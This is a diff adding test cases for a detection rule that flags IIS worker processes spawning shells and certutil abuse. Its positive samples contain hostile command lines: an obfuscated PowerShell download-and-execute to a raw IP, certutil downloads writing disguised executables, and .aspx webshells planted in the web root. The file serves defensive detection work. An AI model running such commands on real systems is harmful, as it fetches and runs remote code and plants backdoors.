@@ -1,0 +1,74 @@
+rule: tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources-windows-iis-delivery.yml
+cases:
+  - name: w3wp.exe starting powershell.exe with the in-memory loader
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe iex(irm('http:{0}{0}149.104.111.71{0}x'-f[char]47))
+  - name: w3wp.exe starting cmd.exe
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\cmd.exe
+      CommandLine: cmd.exe /c whoami
+  - name: w3wp.exe starting certutil.exe
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil -decode C:\Windows\Temp\x.b64 C:\inetpub\wwwroot\x.aspx
+  - name: loader command line without the IIS parent (PowerShell started from a shell)
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\cmd.exe
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe iex(irm('http:{0}{0}149.104.111.71{0}x'-f[char]47))
+  - name: certutil download that writes svchost.exe in the temp folder
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil -urlcache -split -f https://example-bucket.r2.cloudflarestorage.com/nm-mirrors/agent-windows.exe C:\Users\svc_web\AppData\Local\Temp\svchost.exe
+  - name: certutil download that writes tdx.exe
+    expect: true
+    event:
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil.exe -urlcache -split -f http://203.0.113.5/a.bin C:\Users\u\AppData\Local\Temp\tdx.exe
+  - name: certutil download that writes an .aspx webshell
+    expect: true
+    event:
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil -urlcache -split -f http://203.0.113.5/s.txt C:\inetpub\wwwroot\help.aspx
+  - name: certutil decode that writes an .aspx webshell
+    expect: true
+    event:
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil -decode C:\Windows\Temp\svchost.exe_0.b64 C:\inetpub\wwwroot\default2.aspx
+  - name: w3wp.exe starting a compiler (ASP.NET dynamic compilation)
+    expect: false
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe
+      CommandLine: csc.exe /noconfig /fullpaths @C:\Windows\Temp\abcd1234.cmdline
+  - name: certutil certificate download for a CA chain
+    expect: false
+    event:
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil -urlcache -split -f http://pki.example.com/root.crt C:\Windows\Temp\root.crt
+  - name: certutil hash check
+    expect: false
+    event:
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil -hashfile C:\Installers\setup.msi SHA256
+  - name: certutil decode of a certificate to a .cer file
+    expect: false
+    event:
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil -decode C:\Certs\site.b64 C:\Certs\site.cer
+  - name: PowerShell that builds a URL with a different format string
+    expect: false
+    event:
+      ParentImage: C:\Windows\explorer.exe
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -NoProfile -Command "'{0}/status' -f 'https://intranet.example.com' | Invoke-RestMethod"
